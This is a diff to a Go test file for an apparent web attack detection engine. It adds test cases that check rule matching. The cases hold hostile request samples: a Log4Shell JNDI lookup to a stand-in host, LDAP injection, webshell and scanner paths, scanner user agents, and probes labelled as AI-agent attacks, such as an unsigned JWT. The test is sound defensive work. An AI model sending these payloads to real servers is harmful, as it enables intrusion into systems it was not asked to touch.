@@ -520,9 +520,19 @@ func TestBuiltinPayloadsAllTheThingsRules(t *testing.T) {
 		{"Log4Shell", "/", "", "", "X-Api-Version: ${jndi:ldap://evil.tld/a}", "Mozilla/5.0", "crlf_ldap"},
 		{"LDAP Inj", "/users", "uid=*)(|(uid=*", "", "", "Mozilla/5.0", "crlf_ldap"},
 		{"Sensitive Env", "/.env.production", "", "", "", "Mozilla/5.0", "scanner"},
+		{"Source Map Probe", "/packs/js/main-abc.js.map", "", "", "", "Mozilla/5.0", "scanner"},
 		{"Actuator Heapdump", "/actuator/heapdump", "", "", "", "Mozilla/5.0", "scanner"},
 		{"Upload Double Ext", "/wp-content/uploads/2026/evil.php.jpg", "", "", "", "Mozilla/5.0", "webshell_probe"},
+		{"ARTEX Dropped Webshell", "/z1219.jsp", "", "", "", "Mozilla/5.0", "webshell_probe"},
 		{"Scanner UA", "/", "s=hello", "", "", "sqlmap/1.8.2", "scanner"},
+		{"ARTEX UA", "/", "", "", "", "artex-enrich/1.0", "scanner"},
+		{"Norma UA", "/", "", "", "", "norma/0.4", "scanner"},
+		{"ScopeWeaver UA", "/", "", "", "", "ScopeWeaver/2.1", "scanner"},
+		{"ARTEX Header Probe", "/", "", "", "X-ARTX-KEY: test", "Mozilla/5.0", "agentic_attack"},
+		{"ARTEX Decoy Path", "/zzz-nonexistent-xyz123", "", "", "", "Mozilla/5.0", "agentic_attack"},
+		{"ARTEX OAuth Probe", "/oauth/callback", "code=AAAA&state=notvalidb64!!", "", "", "Mozilla/5.0", "agentic_attack"},
+		{"Unsigned JWT Probe", "/api/me", "token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.e30.", "", "", "Mozilla/5.0", "agentic_attack"},
+		{"ARTEX LLM Output Probe", "/run", "", "cmd=Write-Output BB AAAA OKQUOTED", "", "Mozilla/5.0", "agentic_attack"},
 	}
 	for _, a := range attacks {
 		matched, ok := eng.Match(a.path, a.query, a.body, a.header, a.ua, "203.0.113.50")
